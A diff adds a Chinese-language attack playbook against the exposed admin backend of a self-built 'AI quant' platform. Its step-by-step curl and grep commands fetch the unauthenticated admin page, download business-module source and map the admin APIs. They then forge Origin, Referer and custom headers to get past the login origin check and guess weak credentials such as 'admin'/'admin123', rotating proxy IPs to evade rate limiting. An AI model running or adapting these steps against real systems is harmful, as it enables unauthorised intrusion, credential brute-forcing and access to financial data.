@@ -1,0 +1,68 @@
+# 自研「AI 量化」平台总后台 /admin/ 无鉴权暴露 + 业务源码可下载
+
+## 适用/前置
+- 目标为自研中文后台，路径形如 `/admin/`，前端为中文命名的静态 JS（`/static/财务.js`、`/static/聊天.js`、`/static/通话.js`），API 前缀 `/admin/api/`，POST 需自定义头 `X-Zhenwu: 1`。
+- 前置条件：**无**。整个入口与静态资源不需要任何 Cookie/Token。
+- 单发、间隔 ≥2s；一旦出现 429 停手 10 分钟（登录限流按 IP 计）。
+
+## 步骤与请求
+
+### 1) 确认后台入口与页面结构（判据：200 + 大体积 HTML + 页签清单）
+```bash
+curl -sS -A "$ARTEX_UA" -D - -o admin.html "https://TARGET/admin/"
+# 期望：HTTP 200，Body 60~80KB 级，<title>...总后台</title>
+grep -oE '概览|会员|交易账户|财务|订单|兑换码|佣金|提现|工单|交易服务器|设置|操作记录' admin.html | sort -u
+```
+页面若直接列出 12 个后台页签且无跳转登录页，即"后台壳无鉴权暴露"。注意：**页面无鉴权 ≠ 接口无鉴权**，下一步必须分测。
+
+### 2) 下载业务模块源码（判据：200 + 中文 JS 源码 + 服务器路径注释）
+```bash
+# 中文文件名必须 URL 编码后再请求
+for f in 财务聊天通话会员提现订单; do
+ u=$(python3 -c "import urllib.parse,sys;print(urllib.parse.quote(sys.argv[1]))" "$f")
+ curl -sS -A "$ARTEX_UA" -o "static_$f.js" -w "$f %{http_code} %{size_download}B\n" "https://TARGET/static/$u.js"
+done
+grep -nE '服务器|\.py|\.php|/admin/api/|fetch\(' static_*.js | head -80
+```
+命中特征：源码注释里引用服务器绝对/相对路径（如 `会员中心/财务.py`）、说明前后台模块"共用同一套规则/口径"——可用于推断后端语言、目录结构与业务流程（提现审核、佣金结算等）。
+
+### 3) 提取后台 API 地图
+```bash
+grep -ohE 'fetch\("/admin/api/[^"]*"' static_*.js admin.html | sed -E 's/.*"(\/admin\/api\/[^"]*)".*/\1/' | sort -u > api_paths.txt
+wc -l api_paths.txt
+```
+
+### 4) 定性探测：接口是否有会话校验
+```bash
+curl -sS -o - -w " [%{http_code}]\n" "https://TARGET/admin/api/overview"
+# 期望 401 {"未登录":true}
+```
+判据：全部 `/admin/api/*` 返回 401「未登录」→ 鉴权口正常，**唯一的入口就是登录**；若个别接口 200 出数据，直接按未授权数据接口处理（另立条目）。
+
+### 5) 登录接口的来源校验校准（关键坑）
+```bash
+# 裸请求：会被来源校验拦
+curl -sS -X POST "https://TARGET/admin/api/login" -H 'Content-Type: application/json' \
+ -d '{"账号":"admin","密码":"admin123"}'
+# → 403 {"说明":"请求来源不对"}
+
+# 补齐来源头 + 自定义头
+curl -sS -X POST "https://TARGET/admin/api/login" \
+ -H 'Content-Type: application/json' -H 'X-Zhenwu: 1' \
+ -H 'Origin: https://TARGET' -H 'Referer: https://TARGET/admin/' \
+ -d '{"账号":"admin","密码":"admin123"}'
+# → 401 {"成功":false,"说明":"账号或密码不对"} = 已过来源校验，进入凭据校验
+```
+判据要点：`403 请求来源不对` / `401 账号或密码不对` / `429 尝试太多次，10 分钟后再试` 三态可区分。**任何 401 凭证类判定都必须先过 403 那关**，否则会误判"账号不存在"。
+
+### 6) 弱凭据线（控速）
+- 每次尝试间隔 ≥3s，单账号 ≤10 次/10 分钟；出现 429 立即停止并等 10 分钟或换出口 IP。
+- 优先试中文字段名（`账号`/`密码`），很多国产自研系统不认 `username/password`。
+- 若拿到 200/成功会话，再用 `api_paths.txt` 里的财务/提现/佣金接口做后台面测绘（此时为授权后操作）。
+
+## 失败常见原因
+- `/admin/` 404：后台路径被改（试 `/manage/`、`/system/`、`/houtai/`），或需正确 Host/vhost。
+- 静态 JS 404：中文文件名未 URL 编码；或用 `?v=时间戳` 版本参数（版本参数不影响内容，仅缓存）。
+- 登录始终 403：缺 `X-Zhenwu` 或 Origin/Referer 与站点域名不一致；跨域/换域名时必须同步改这三个头。
+- 一直 429：出口 IP 已被限流桶标记，`proxy_pool_control rotate` 换 IP 或等 10 分钟；不要并发。
+- 401「账号不对」但确定存在：可能字段名不对（看 `账号/密码` 的具体 key，从登录页 JS 的 fetch body 里照抄）。
